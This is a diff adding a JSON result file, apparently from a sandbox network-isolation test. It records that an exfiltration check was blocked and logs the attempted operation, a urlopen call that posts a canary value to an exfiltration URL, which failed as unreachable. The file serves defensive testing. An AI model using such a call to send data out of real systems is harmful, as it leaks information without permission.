@@ -1,0 +1,15 @@
+{
+  "exfiltration": {
+    "verdict": "blocked",
+    "errors": [
+      {
+        "operation": "urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)",
+        "type": "URLError",
+        "errno": 101,
+        "name": "ENETUNREACH",
+        "http_code": null,
+        "message": "<urlopen error [Errno 101] Network is unreachable>"
+      }
+    ]
+  }
+}
